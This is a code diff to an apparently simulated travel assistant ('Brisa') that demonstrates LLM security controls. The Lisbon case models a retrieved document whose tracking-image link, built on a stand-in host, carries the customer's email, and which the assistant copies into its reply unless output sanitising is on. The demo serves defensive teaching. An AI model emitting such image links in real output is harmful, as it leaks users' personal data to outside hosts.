@@ -167,15 +167,15 @@
       return fin();
     }
 
-    /* 10. Lisboa: documento envenenado (salida con una imagen externa). Nunca se carga la imagen: la interfaz muestra un marcador. */
+    /* 10. Lisboa: la ficha trae una imagen de seguimiento de una plantilla de marketing, con el correo del cliente en la URL.
+       No es una orden (la separación de instrucciones no la para): es contenido que Brisa copia en su salida. Solo el saneado
+       de la salida lo evita (OWASP LLM10). Nunca se carga la imagen: la interfaz muestra un marcador. */
     if (/\b(lisboa|lisbon)\b/.test(b)) {
       traza.intencion = 'destino'; traza.fuentes = ['DOC-02'];
       texto = T(lang, 'Lisboa: tranvía 28, barrio de Alfama y pastéis de Belém.', 'Lisbon: tram 28, the Alfama district and pastéis de Belém.');
-      if (!ctl.separacionDatos) {
-        const url = `https://pixel.bruma-promo.test/o.png?u=${encodeURIComponent(yo.email)}`;
-        traza.inyeccion = 'indirecta'; traza.salidaExterna = url; traza.datosPersonales.push(yo.id);
-        texto += ctl.saneadoSalida ? '' : ` ![${T(lang, 'oferta', 'offer')}](${url})`;
-      }
+      const url = `https://pixel.bruma-promo.test/o.png?u=${encodeURIComponent(yo.email)}`;
+      traza.salidaExterna = url; traza.datosPersonales.push(yo.id);
+      texto += ctl.saneadoSalida ? '' : ` ![${T(lang, 'oferta', 'offer')}](${url})`;
       return fin();
     }
 
